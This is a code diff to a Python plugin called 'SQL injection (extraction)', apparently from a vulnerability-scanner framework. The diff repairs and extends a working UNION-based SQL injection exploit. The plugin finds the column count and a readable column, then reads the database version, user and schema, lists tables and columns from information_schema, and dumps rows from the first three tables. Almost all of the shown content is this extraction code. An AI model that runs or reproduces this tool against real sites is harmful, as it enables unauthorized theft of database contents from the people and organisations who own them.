@@ -6,12 +6,13 @@ nothing, so only the injected row renders. The baseline is therefore the same
 page with the replacement value and no quote, not the untouched page.
 
 Responses are compared by content similarity, never by byte length. A quote must
-move the page away from that baseline and a comment must bring it back. The
-column count is then measured with UNION ALL and a marker, and the readable
-column is located before anything is read.
+move the page away from that baseline and a comment must bring it back.
 
-Every exit writes a trace to sqli-break.txt so a failed run can be read instead
-of guessed at.
+Every expression that carries its own FROM is wrapped in parentheses, because
+FROM belongs to the SELECT and not to CONCAT. Each read is traced with its length
+so an empty result can be told apart from an unreachable one.
+
+Every exit writes a trace to sqli-break.txt.
 """
 
 from __future__ import annotations
@@ -135,7 +136,7 @@ class SqliDump(PocPlugin):
     id = "poc.sqli_dump"
     name = "SQL injection (extraction)"
     description = "Confirms the break, then reads version, schema, tables and rows."
-    version = "1.7.0"
+    version = "1.8.0"
     order = 42
     needs = ("crawl",)
 
@@ -231,7 +232,8 @@ class SqliDump(PocPlugin):
 
     def _columns(self, ctx: PocContext, url: str, name: str, value: str,
                  quote_char: str, comment: str, diag: list) -> int:
-        cell = f"CONCAT(0x{SEP.encode().hex()},0x{FLAG.encode().hex()},0x{SEP.encode().hex()})"
+        cell = (f"CONCAT(0x{SEP.encode().hex()},0x{FLAG.encode().hex()},"
+                f"0x{SEP.encode().hex()})")
         for count in range(1, MAX_COLUMNS + 1):
             cells = [cell] * count
             probe = ctx.http.get(self._union(url, name, value, quote_char,
@@ -246,7 +248,8 @@ class SqliDump(PocPlugin):
 
     def _text_column(self, ctx: PocContext, url: str, name: str, value: str,
                      quote_char: str, width: int, comment: str) -> int:
-        cell = f"CONCAT(0x{SEP.encode().hex()},0x{FLAG.encode().hex()},0x{SEP.encode().hex()})"
+        cell = (f"CONCAT(0x{SEP.encode().hex()},0x{FLAG.encode().hex()},"
+                f"0x{SEP.encode().hex()})")
         for index in range(width):
             cells = ["NULL"] * width
             cells[index] = cell
@@ -308,14 +311,17 @@ class SqliDump(PocPlugin):
             return
 
         def read(expression: str) -> str:
-            return self._read(ctx, url, name, value, quote_char, width, index,
-                              expression, comment)
+            got = self._read(ctx, url, name, value, quote_char, width, index,
+                             expression, comment)
+            diag.append("read " + expression[:44] + " -> " + str(len(got)))
+            return got
 
-        version = read("@@version")
+        version = read("@@version") or read("VERSION()")
         schema = read("DATABASE()")
-        user = read("USER()")
-        tables_raw = read("GROUP_CONCAT(TABLE_NAME SEPARATOR 0x2c) FROM "
-                          "information_schema.TABLES WHERE TABLE_SCHEMA=DATABASE()")
+        user = read("USER()") or read("CURRENT_USER()")
+        tables_raw = read(
+            "(SELECT GROUP_CONCAT(TABLE_NAME SEPARATOR 0x2c) FROM "
+            "information_schema.TABLES WHERE TABLE_SCHEMA=DATABASE())")
         tables = [item for item in tables_raw.split(",") if item.strip()][:MAX_TABLES]
 
         report = [f"parameter : {name}", f"filler    : {value}",
@@ -327,9 +333,9 @@ class SqliDump(PocPlugin):
 
         for table in tables[:3]:
             columns_raw = read(
-                "GROUP_CONCAT(COLUMN_NAME SEPARATOR 0x2c) FROM "
+                "(SELECT GROUP_CONCAT(COLUMN_NAME SEPARATOR 0x2c) FROM "
                 "information_schema.COLUMNS WHERE TABLE_SCHEMA=DATABASE() "
-                f"AND TABLE_NAME=0x{table.encode().hex()}")
+                f"AND TABLE_NAME=0x{table.encode().hex()})")
             columns = [item for item in columns_raw.split(",") if item.strip()]
             report.append(f"[{table}] {', '.join(columns)}")
             if not columns:
@@ -337,8 +343,8 @@ class SqliDump(PocPlugin):
             picked = columns[:4]
             for offset in range(MAX_ROWS):
                 row = read(
-                    "CONCAT_WS(0x7c," + ",".join(picked) + ") FROM "
-                    f"`{table}` LIMIT {offset},1")
+                    "(SELECT CONCAT_WS(0x7c," + ",".join(picked) + ") FROM "
+                    f"`{table}` LIMIT {offset},1)")
                 if not row:
                     break
                 report.append(f"  {row}")
